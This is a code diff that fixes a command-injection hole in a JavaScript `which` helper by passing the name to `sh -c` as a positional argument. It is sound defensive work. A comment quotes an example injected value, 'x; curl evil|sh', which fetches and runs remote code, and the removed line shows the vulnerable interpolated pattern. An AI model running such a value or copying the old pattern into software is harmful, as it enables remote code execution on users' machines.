@@ -74,7 +74,8 @@ function which(name) {
   } catch {
     // Fall through to the shell probe.
   }
-  const probe = process.platform === "win32" ? spawnSync("where", [name], {encoding: "utf-8"}) : spawnSync("sh", ["-c", `command -v ${name}`], {encoding: "utf-8"});
+  // The shell probe takes the candidate as a POSITIONAL argument, never interpolated (BROWSER is a dotfiles-sourced env var; a value like "x; curl evil|sh" executed verbatim under the old template string).
+  const probe = process.platform === "win32" ? spawnSync("where", [name], {encoding: "utf-8"}) : spawnSync("sh", ["-c", 'command -v "$1"', "sh", name], {encoding: "utf-8"});
   const out = (probe.stdout || "").split("\n")[0].trim();
   return out || null;
 }
